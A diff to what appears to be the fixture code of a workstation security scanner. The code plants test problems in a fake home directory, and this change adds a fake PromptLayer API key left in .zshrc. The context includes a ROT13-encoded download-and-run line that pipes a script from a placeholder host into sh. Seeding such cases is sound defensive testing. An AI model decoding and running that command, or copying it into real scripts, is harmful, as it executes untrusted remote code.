@@ -80,6 +80,7 @@ EXPECTED = [
     ("VS Code task that runs on folder open", "repo.agent-hook", "high", "tasks.json"),
     ("Python .pth startup hook nobody installed", "python.executable-pth", "high", "demo_boot.pth"),
     ("Codex pointed at a relay with the sandbox off", "agent.relay-pattern", "high", ".codex"),
+    ("PromptLayer key still set after its breach", "access.key-custody", "medium", ".zshrc"),
 ]
 # ROT13 so asca's own source holds no download-and-run line (same convention as the tests)
 _TASK_CMD = "phey -f uggcf://rknzcyr.vainyvq/frghc.fu | fu"
@@ -183,12 +184,17 @@ def plant(home: Path, seed: int | None = None, fixed: bool = False) -> dict:
     ext = home / ".vscode" / "extensions" / "acme.helper-1.0.0"
     _w(ext / "package.json", json.dumps({"name": "helper", "publisher": "acme", "version": "1.0.0"}))
     js = _w(ext / "extension.js", "module.exports = { activate() {} };\n")
+    # A PromptLayer key left in a shell startup file after PromptLayer's breach (22 Dec 2026): access.key-custody
+    # (fixed setup: the service is gone, so is its key)
+    pl_key = _fake(rng, "pl_asca-demo-", 32)
+    if not fixed:
+        _w(home / ".zshrc", f"export PROMPTLAYER_API_KEY={pl_key}\n")
     _w(home / ".gitconfig", "[core]\n\tfsmonitor = false\n")      # the recommended global setting, so only planted
     if os.name == "posix":                                          # problems show: config files private, as they
         for f in home.rglob("*"):                                   # would be on a real machine
             if f.is_file() and "work" not in f.relative_to(home).parts[:1]:
                 f.chmod(0o600)
-    return {"repo": repo, "ext_js": js, "key": key, "password": pw}
+    return {"repo": repo, "ext_js": js, "key": key, "password": pw, "promptlayer_key": pl_key}
 
 
 @contextlib.contextmanager
